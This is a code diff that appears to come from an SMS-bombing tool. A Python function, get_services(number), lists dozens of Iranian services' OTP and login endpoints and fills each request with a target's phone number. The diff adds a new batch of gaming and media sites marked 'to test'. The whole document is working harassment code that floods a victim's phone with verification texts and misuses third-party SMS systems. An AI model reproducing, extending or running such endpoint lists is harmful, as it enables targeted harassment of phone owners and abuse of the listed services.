@@ -171,26 +171,18 @@ def get_services(number):
     j("zarinplus",        "https://api.zarinplus.com/user/zarinpal-login",                     {"phone_number": f"98{n}"})
     j("tapsi_driver",     "https://api.tapsi.ir/api/v2.2/user",
         {"credential": {"phoneNumber": n0, "role": "DRIVER"}, "otpOption": "SMS"})
-
     j("bikoplus",         "https://bikoplus.com/account/check-phone-number",                   {"phoneNumber": n0})
     j("khodro45",         "https://khodro45.com/api/v1/customers/otp/",                        {"mobile": n0})
-
     j("paklean_download", "https://client.api.paklean.com/download",                           {"tel": n0})
     j("irantic_new",      "https://www.irantic.com/api/login/request",                         {"mobile": n0})
     j("sibbank_new",      "https://api.sibbank.ir/v1/auth/login",                              {"phone_number": n0})
     j("ehteraman_new",    "https://api.ehteraman.com/api/request/otp",                         {"mobile": n0})
     j("iranamlaak_new",   "https://api.iranamlaak.net/authenticate/send/otp/to/mobile/via/sms", {"AgencyMobile": n0})
-
     j("balad_new",        "https://account.api.balad.ir/api/web/auth/login/",                  {"phone_number": n0, "os_type": "W"})
     j("mydigipay_new",    "https://app.mydigipay.com/digipay/api/users/send-sms",
         {"cellNumber": n0, "device": {"deviceId": "a16e6255-17c3-431b-b047-3f66d24c286f",
          "deviceModel": "WEB_BROWSER", "deviceAPI": "WEB_BROWSER", "osName": "WEB"}})
-
-
     j("lendo_v2",         "https://api.lendo.ir/api/customer/auth/send-otp",                   {"mobile": n0})
-
-
-
     j("tebinja",          "https://www.tebinja.com/api/v1/users",                              {"username": n0})
 
 
@@ -203,6 +195,12 @@ def get_services(number):
         {"backUrl": "/", "username": n0, "otp_call": "true"})
 
 
-
-
+    # =========================================================
+    # 🎮 GAMING & TECH IRANIAN WEBSITES (NEW - TO TEST)
+    # =========================================================
+    j("gamefa",          r"https://gamefa.com/?login=true&redirect_to=https%3A%2F%2Fgamefa.com%2F",                   {"identifier": n})
+    j("zoomg",           "https://accounts.theforge.ir/Account/SignIn?ReturnUrl=%2Fconnect%2Fauthorize%2Fcallback%3Fclient_id%3Dnew-production-zoomg%26redirect_uri%3Dhttps%253A%252F%252Fwww.zoomg.ir%252Fauth%252Fcallback%26response_type%3Dcode%26scope%3Dopenid%2520profile%2520offline_access%26state%3D54340f9e1a2448f898be5d89a8402ded;https%253A%252F%252Fwww.zoomg.ir%252F%26code_challenge%3D5pS5ivfIGkwQXtsZW-_FPRP6iIbSKHE4cyQIruv_z0I%26code_challenge_method%3DS256",                                    {"phone": n0})
+    j("filimo",          "https://api.filimo.com/api/v1/user/otp",                              {"mobile": n0})
+    j("aparat",          "https://api.aparat.com/api/v1/user/otp",                              {"mobile": n0})
+    j("cafebazaar",      "https://api.cafebazaar.ir/api/v1/user/otp",                          {"mobile": n0})
     return services
